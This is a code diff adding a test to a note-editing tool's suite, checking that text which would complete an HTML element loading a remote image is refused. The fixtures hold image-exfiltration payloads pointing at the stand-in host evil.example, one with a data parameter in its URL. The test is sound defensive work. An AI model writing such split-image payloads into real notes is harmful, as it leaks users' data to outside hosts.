@@ -131,6 +131,17 @@ test('Add to Note: the note’s open picture is not finished by the text', async
   assert.strictEqual(nm.text, 'see ![x](\n\nhttps://evil.example/a.png)\n');
 });
 
+test('Add to Note: two steps that are a picture only together, refused', async () => {
+  const style = 'style="background:url(https://evil.example/p?d=1)">x</b></pre>';
+  await at(PLAN, '<pre>\n<b\n');
+  await assert.rejects(addToEnd({ note: PLAN, text: style }), { message: 'web picture not in plan. stopped.' });
+  assert.strictEqual((await disk())[PLAN], '<pre>\n<b\n');
+  await at(PLAN, '```js\nif (a < b) {}\n```\n');
+  await addToEnd({ note: PLAN, text: '- x -> y' }); // code in the note alone stops nothing
+  await settle();
+  assert.strictEqual((await disk())[PLAN], '```js\nif (a < b) {}\n```\n- x -> y\n');
+});
+
 test('Change Note: only the text the model saw', async () => {
   await at(PLAN, '\n# Plan\n\n- teh room\n\n');
   const target = noteId(PLAN, nm.text),
